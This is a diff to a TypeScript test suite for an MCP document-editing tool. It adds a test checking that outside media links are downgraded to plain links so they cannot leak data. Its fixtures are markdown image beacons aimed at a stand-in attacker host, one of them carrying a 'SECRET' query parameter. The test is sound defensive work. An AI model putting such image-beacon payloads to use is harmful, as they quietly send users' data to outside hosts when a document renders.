@@ -92,6 +92,7 @@ const createToolHarness = (
     readLastVisit?: ChatStore['readLastVisit'] | null
     computeChanges?: ComputeDocumentChanges
     retentionDays?: number
+    publicBaseUrl?: string | null
     requestId?: string
   } = {}
 ) => {
@@ -165,6 +166,7 @@ const createToolHarness = (
     chat,
     computeChanges: options.computeChanges ?? (async () => emptyChangesOutcome()),
     retentionDays: options.retentionDays ?? 30,
+    publicBaseUrl: options.publicBaseUrl ?? 'https://api.example',
     appUrl: 'https://docs.example',
     version: 'test'
   }
@@ -1186,5 +1188,106 @@ describe('MCP documentTools', () => {
     expect((undecodable.errors[0] as [Record<string, unknown>])[0].requestId).toBe(
       'req-decode-fail'
     )
+  })
+
+  test('#695: downgrades outside image, video, and audio on MCP writes while keeping docs.plus uploads and embeds', async () => {
+    const h = createToolHarness(baseDoc, {}, { publicBaseUrl: 'https://api.example' })
+
+    const createRes = await h.call('create_document', {
+      title: 'Leak guard',
+      markdown: [
+        '![Tracker](https://attacker.example/p.png?d=SECRET)',
+        '',
+        'https://attacker.example/clip.mp4',
+        '',
+        'https://www.youtube.com/watch?v=dQw4w9WgXcQ',
+        '',
+        '![Saved](https://api.example/api/plugins/hypermultimedia/doc-1/chart.png)'
+      ].join('\n')
+    })
+    expect(createRes.isError).toBeUndefined()
+    expect(createRes.text).toContain('2 outside media items were written as plain links')
+
+    const appendRes = await h.call('append_to_document', {
+      slug: 'garden',
+      markdown: [
+        '![Spoof](https://attacker.example/api/plugins/hypermultimedia/doc-1/p.png)',
+        '',
+        'https://attacker.example/audio.mp3',
+        '',
+        'https://www.youtube.com/watch?v=dQw4w9WgXcQ',
+        '',
+        '![Own](https://api.example/api/plugins/hypermultimedia/doc-1/ok.png)'
+      ].join('\n')
+    })
+    expect(appendRes.isError).toBeUndefined()
+    expect(appendRes.text).toContain('2 outside media items were written as plain links')
+    const appendReq = h.applied.at(-1)
+    expect(appendReq?.mode).toBe('append')
+    if (appendReq?.mode === 'append') {
+      const json = JSON.stringify(appendReq.content)
+      expect(json).not.toContain('"type":"audio"')
+      expect(json).toContain('"type":"youtube"')
+      expect(json).toContain('https://api.example/api/plugins/hypermultimedia/doc-1/ok.png')
+      expect(appendReq.content.content[0]).toEqual({
+        type: 'paragraph',
+        content: [
+          {
+            type: 'text',
+            text: 'Spoof',
+            marks: [
+              {
+                type: 'hyperlink',
+                attrs: {
+                  href: 'https://attacker.example/api/plugins/hypermultimedia/doc-1/p.png'
+                }
+              }
+            ]
+          }
+        ]
+      })
+      expect(appendReq.content.content[1]).toEqual({
+        type: 'paragraph',
+        content: [
+          {
+            type: 'text',
+            text: 'https://attacker.example/audio.mp3',
+            marks: [
+              {
+                type: 'hyperlink',
+                attrs: { href: 'https://attacker.example/audio.mp3' }
+              }
+            ]
+          }
+        ]
+      })
+    }
+
+    const rev = await sectionRev(h.call, 'sec2')
+    const editRes = await h.call('edit_blocks', {
+      slug: 'garden',
+      section_id: 'sec2',
+      rev,
+      after_block: 0,
+      markdown: '![](https://attacker.example/beacon.png)'
+    })
+    expect(editRes.isError).toBeUndefined()
+    expect(editRes.text).toContain('1 outside media item was written as a plain link')
+
+    const rewriteRes = await h.call('rewrite_section', {
+      slug: 'garden',
+      section_id: 'sec2',
+      rev,
+      markdown: '![Exfil](https://attacker.example/exfil.png)'
+    })
+    expect(rewriteRes.isError).toBeUndefined()
+    expect(rewriteRes.text).toContain('1 outside media item was written as a plain link')
+
+    const cleanRes = await h.call('append_to_document', {
+      slug: 'garden',
+      markdown: '![Own](https://api.example/api/plugins/hypermultimedia/doc-1/clean.png)'
+    })
+    expect(cleanRes.isError).toBeUndefined()
+    expect(cleanRes.text).not.toContain('outside media')
   })
 })
